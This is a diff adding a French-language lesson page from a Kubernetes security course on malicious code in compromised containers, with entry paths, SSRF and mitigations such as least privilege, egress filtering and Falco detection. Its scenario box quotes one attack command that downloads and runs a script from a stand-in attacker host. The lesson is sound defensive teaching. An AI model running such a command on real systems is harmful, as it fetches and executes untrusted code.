@@ -1,0 +1,74 @@
+<!doctype html>
+<html lang="fr">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Code malveillant et application compromise · Cours Kubernetes</title>
+<link rel="stylesheet" href="../../../assets/css/style.css">
+<script src="../../../assets/js/nav.js" data-page="kcsa/04-kubernetes-threat-model/02-malicious-code-execution/01-code-malveillant"></script>
+</head>
+<body>
+<main class="content">
+<h1>Code malveillant et application compromise</h1>
+<p class="lead">L'attaque commence presque toujours par l'exécution de code non désiré dans un conteneur : une faille de l'application, une dépendance piégée, ou une image malveillante. La question n'est pas « est-ce que ça arrivera ? » mais « que pourra faire ce code ? ».</p>
+
+<div class="box scenario"><span class="box-title">🍕 Le scénario</span>
+<p>Étape ① de l'incident : une requête HTTP piégée envoyée au service <code>livraison</code> exploitait une bibliothèque vulnérable et lançait <code>sh -c "curl http://evil.example/x | sh"</code> dans le conteneur.</p>
+</div>
+
+<div class="box idea"><span class="box-title">💡 L'idée : trois chemins d'entrée, une même parade</span>
+<ul>
+<li><strong>Application vulnérable</strong> : injection, désérialisation, RCE dans une bibliothèque (par exemple Log4Shell), SSRF.</li>
+<li><strong>Composant piégé</strong> : dépendance ou image compromise dans la supply chain (code malveillant <em>dès le build</em>).</li>
+<li><strong>Image malveillante déployée</strong> : un utilisateur (ou un attaquant avec des droits) lance une image hostile.</li>
+</ul>
+<p>Parade en deux temps : <strong>réduire la probabilité</strong> (scan, mises à jour, supply chain, admission) et <strong>réduire l'impact</strong> (moindre privilège, isolation, détection).</p>
+</div>
+
+<h2>🗺️ Le schéma</h2>
+<figure class="schema">
+<svg viewBox="0 0 680 210" role="img" aria-label="Chemins d'entrée du code malveillant et barrières">
+  <rect class="rd" x="10" y="15" width="170" height="50" rx="10"/><text class="t ts tb" x="95" y="37">faille applicative</text><text class="t ts" x="95" y="53">RCE, injection, SSRF</text>
+  <rect class="rd" x="10" y="80" width="170" height="50" rx="10"/><text class="t ts tb" x="95" y="102">dépendance piégée</text><text class="t ts" x="95" y="118">supply chain</text>
+  <rect class="rd" x="10" y="145" width="170" height="50" rx="10"/><text class="t ts tb" x="95" y="167">image malveillante</text><text class="t ts" x="95" y="183">déployée</text>
+  <rect class="pd" x="270" y="60" width="160" height="90" rx="12"/><text class="t tb" x="350" y="88">code exécuté</text><text class="t ts" x="350" y="108">dans le conteneur</text><text class="t ts" x="350" y="126">(le pied dans la porte)</text>
+  <path class="lnr" d="M180,40 C230,40 240,80 266,90"/><path class="lnr" d="M180,105 H266"/><path class="lnr" d="M180,170 C230,170 240,130 266,120"/>
+  <rect class="nd" x="500" y="20" width="170" height="170" rx="12"/><text class="t tb tg" x="585" y="44">limiter l'impact</text>
+  <text class="t ts" x="585" y="70">non root, drop ALL</text><text class="t ts" x="585" y="90">rootfs en lecture seule</text><text class="t ts" x="585" y="110">image distroless</text><text class="t ts" x="585" y="130">pas de jeton SA</text><text class="t ts" x="585" y="150">egress filtré</text><text class="t ts" x="585" y="170">détection Falco</text>
+  <path class="ln" d="M430,105 H496"/>
+</svg>
+<figcaption>On ne peut pas empêcher toutes les failles ; on peut rendre leur exploitation inutile.</figcaption>
+</figure>
+
+<h2>Ce que le conteneur compromis permet… ou pas</h2>
+<div class="table-wrap"><table>
+<tr><th>Ce que l'attaquant tente</th><th>Ce qui l'en empêche</th></tr>
+<tr><td>Télécharger et lancer un binaire</td><td><code>readOnlyRootFilesystem</code>, egress filtré, pas de curl/shell (distroless)</td></tr>
+<tr><td>Utiliser les droits de l'application sur l'API</td><td><code>automountServiceAccountToken: false</code>, RBAC minimal</td></tr>
+<tr><td>Devenir root ou sortir du conteneur</td><td>non root, pas d'escalade, PSS restricted, seccomp</td></tr>
+<tr><td>Joindre d'autres services</td><td>NetworkPolicy default deny, mTLS</td></tr>
+<tr><td>Passer inaperçu</td><td>Falco/Tetragon, alertes sur la dérive</td></tr>
+</table></div>
+
+<h2>Un cas particulier : SSRF</h2>
+<p>Une faille <strong>SSRF</strong> (<em>Server-Side Request Forgery</em>) fait émettre par l'application des requêtes vers des adresses choisies par l'attaquant : l'endpoint de métadonnées du cloud, l'API server, des services internes. L'attaquant n'exécute pas de code, mais utilise la position réseau de l'application. Parades : validation des URL, egress filtré, blocage des métadonnées, IMDSv2.</p>
+
+<div class="box pitfalls"><span class="box-title">⚠️ Les pièges</span>
+<ul>
+<li>Un conteneur compromis n'est pas forcément un cluster compromis : tout dépend des <strong>privilèges</strong> donnés au conteneur.</li>
+<li>Le minage de cryptomonnaie (<em>cryptojacking</em>) est l'impact le plus fréquent des clusters compromis.</li>
+<li>Une image malveillante n'a souvent <strong>aucune CVE</strong> : seule la provenance (registre, signature) la trahit.</li>
+</ul></div>
+
+<div class="box retenir"><span class="box-title">📌 À retenir</span>
+<ul>
+<li>Entrées : faille applicative, dépendance piégée, image malveillante.</li>
+<li>Réduire la probabilité : scan, mises à jour, supply chain, admission.</li>
+<li>Réduire l'impact : moindre privilège, isolation, egress filtré, détection.</li>
+</ul></div>
+
+<div class="box emboite"><span class="box-title">🔗 Ça s'emboîte avec…</span>
+<p><span class="spiral">🔁 Code et securityContext</span> (1.6), <span class="spiral">🔁 supply chain</span> (5.1), <span class="spiral">🔁 détection</span> (5.3). La suite logique de l'attaquant : <strong>l'escalade de privilèges</strong>.</p></div>
+</main>
+</body>
+</html>
